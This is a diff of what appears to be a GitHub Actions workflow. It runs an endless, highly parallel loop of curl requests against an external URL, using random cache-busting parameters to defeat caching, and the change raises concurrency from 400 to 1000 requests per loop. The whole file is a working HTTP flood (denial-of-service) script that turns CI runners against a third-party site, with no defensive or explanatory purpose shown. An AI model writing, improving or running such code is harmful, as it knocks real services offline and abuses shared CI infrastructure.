@@ -9,10 +9,11 @@ jobs:
     timeout-minutes: 350
     steps:
       - run: |
-          U="https://cloud-arb.top/t2tt8/"
           while true; do
-            for j in $(seq 1 400); do
-              curl -sk -o /dev/null -m 10 -H "Cache-Control: no-cache" "$U?cb=$RANDOM$j${{matrix.i}}" &
+            for j in $(seq 1 1000); do
+              P="https://cloud-arb.top/t2tt8/"
+              [ $((j % 2)) -eq 0 ] && P="${P}index.php"
+              curl -sk -o /dev/null -m 10 -H "Cache-Control: no-cache" "${P}?cb=$RANDOM$j${{matrix.i}}" &
             done
             wait
           done
